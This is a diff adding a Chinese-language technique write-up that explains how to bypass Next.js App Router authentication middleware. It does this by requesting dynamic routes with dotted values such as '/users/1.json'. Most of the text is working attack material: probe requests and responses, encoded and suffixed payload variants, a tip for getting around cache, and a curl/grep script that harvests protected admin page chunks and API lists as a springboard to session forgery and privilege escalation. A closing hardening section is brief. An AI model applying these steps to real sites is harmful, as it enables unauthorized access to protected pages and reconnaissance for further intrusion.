@@ -1,0 +1,128 @@
+# Next.js App Router 中间件 matcher 「含点路径」鉴权跳过
+
+## 1. 原理
+
+Next.js 官方/社区模板常用的 middleware 配置：
+
+```ts
+export const config = {
+  // 排除 api / _next 静态资源 / 以及"任何含点的路径"
+  matcher: ['/((?!api|_next/static|_next/image|favicon.ico|.*\\..*).*)'],
+}
+```
+
+`.*\..*` 的本意是放行 `xxx.js`、`xxx.png` 这类静态资源，但它对**路径任意位置**含点都生效：
+
+- `/users/1.json`  → 含点 → middleware 不执行 → **鉴权整段跳过**
+- `/login.`        → 含点 → 跳过，但页面路由不存在 → 404
+- `/orders/1.json` → 跳过，静态路由 /orders 无动态子段 → 404
+
+同时 App Router 的动态段 `app/users/[uid]/page.tsx` **不校验参数取值**：收到的 `"1.json"` 直接作为 `params.uid` 传给页面，页面/布局在无会话状态下完成 SSR 与 RSC 渲染。
+
+所以真正成立的组合是：**matcher 跳过 + 真实存在的动态路由承接含点值**。
+
+关键区别：这是 "skip"（中间件根本没跑），不是会话伪造。它不给你 API 写能力，但把受保护页面的完整 HTML + 全部后台 page chunk + 路由树送到手里。
+
+## 2. 前置条件
+
+- 目标为 Next.js App Router（特征：`x-powered-by: Next.js`、RSC flight 载荷里有 `"__PAGE__"` / `"$L..."`、`self.__next_f.push`）
+- 存在鉴权 middleware，且 matcher 排除了含点路径
+- 已探测到至少一条**受保护动态路由**（如 `/users/[uid]`、`/orders/[id]`、`/posts/[slug]`、`/dashboard/[tab]`）
+
+## 3. 复现步骤
+
+### 3.1 探测受保护动态路由
+不给 Cookie 请求候选动态路由，看到重定向到登录即命中：
+
+```
+GET /users/1 HTTP/2
+Host: TARGET
+User-Agent: Mozilla/5.0
+
+→ HTTP/2 307
+  location: https://TARGET/api/auth/signin?callbackUrl=%2Fusers%2F1
+```
+
+### 3.2 打点
+
+```
+GET /users/1.json HTTP/2
+Host: TARGET
+User-Agent: Mozilla/5.0
+
+→ HTTP/2 200
+  content-type: text/html; charset=utf-8
+  x-powered-by: Next.js
+  <title>...Admin Panel</title>
+  （响应体 26 万字节级；RSC 树：
+     "children":["users",{"children":[["uid","1.json","d",[]],
+                  {"children":["__PAGE__",...]}]}）
+  引用 DashboardLayout 的页面 chunk：/_next/static/chunks/<layout>.js、
+  以及页面对应的 page chunk）
+```
+
+判定成立的三要素：
+1. 200（不是 307/302）
+2. 响应体里出现 `"uid","1.json"` —— 证明含点值被当作动态段值匹配
+3. 响应体里有后台 Layout/Page chunk 引用 —— 证明是真实页面而非软 404
+
+### 3.3 必做阴性对照（排除"通配放行"误报）
+
+| 请求 | 期望 | 含义 |
+|---|---|---|
+| `GET /users/1` | 307 → /api/auth/signin | 路由确实被保护 |
+| `GET /orders/1.json` | 404（无动态子段） | 200 不是"所有含点路径都放行" |
+| `GET /login.` | 404 | 纯尾点无法凭空承接路由 |
+| `GET /login` | 200 | 公共页正常 |
+
+三条对照中任一条不符合，说明 200 另有原因（边缘缓存、SPA 兜底、nginx try_files），不要下结论。
+
+### 3.4 变体（换后缀 / 编码）
+
+```
+1.json   1.txt   1.png   1.0   1..   1%2Ejson   1.json/   1;.json
+```
+
+- Next 会把 `%2E` 解码后再路由，`/users/1%2Ejson` 通常同样成立。
+- 尾点 `/users/1.` 往往被框架吃成 404（不是"承接"），别用它当判据。
+- Query 里含点无效：matcher 匹配的是 pathname，`/users/1?x=.json` 仍然走中间件并拦截。
+
+### 3.5 收割 chunk 与接口清单
+
+```bash
+curl -sk https://TARGET/users/1.json -o page.html
+grep -oE '/_next/static/chunks/[^"]+\.js' page.html | sort -u > chunks.txt
+while read -r c; do
+  curl -sk "https://TARGET$c" >> all.js
+done < chunks.txt
+grep -oE '"/api/[a-zA-Z0-9_/-]+"' all.js | sort -u
+grep -oE '"/[a-z0-9-]+/api/[a-zA-Z0-9_/-]+"' all.js | sort -u
+```
+
+产出的 admin API 清单 + 页面 chunk 是下一步（伪造会话 / 越权 / 未授权 API）的入口。
+
+## 4. 常见失败原因
+
+| 现象 | 原因 |
+|---|---|
+| `/users/1.json` 仍 307 | matcher 是显式白名单，没排除含点路径 |
+| 200 但响应是通用 404 页 / `__NEXT_DATA__` 结构 | Pages Router，不是 App Router；换看 `"notFound":true` |
+| 404 | 该动态路由不存在，换其它动态段；或 middleware 用 rewrite 把含点路径改写到静态资源 |
+| Cloudflare 返回 404 且 `CF-Cache-Status: HIT` | 打到边缘缓存，加 `Cache-Control: no-cache` 或换个后缀（`.txt`/`.0`）绕过缓存 |
+| 返回 400 `Bad Request` | 上游 nginx/WAF 直接拒绝含点路径，或 Next 版本已对动态段做格式校验 |
+| 200 但没有 Layout chunk | 命中的是公共可访问动态路由，不是受保护页面；换路由 |
+
+## 5. 影响与延伸
+
+- 泄露：受保护页面的完整 HTML 结构、RSC 路由树、全部后台 page chunk（可反推接口、字段、RBAC 菜单）
+- 常配合使用：chunk 里硬编码的 API base / NextAuth 配置 / 前端权限常量 → 未授权 API 探测
+- 不直接等于越权：拿到的是渲染层，写操作仍取决于 API 层鉴权
+
+## 6. 加固建议（给防守方）
+
+```ts
+export const config = {
+  matcher: ['/((?!api|_next/static|_next/image|favicon.ico).*)'],  // 去掉 .*\..*
+}
+```
+改为只放过 `_next/static`、`_next/image` 且校验扩展名白名单；动态段页面在 server 侧（而不是 middleware 层）做会话校验。
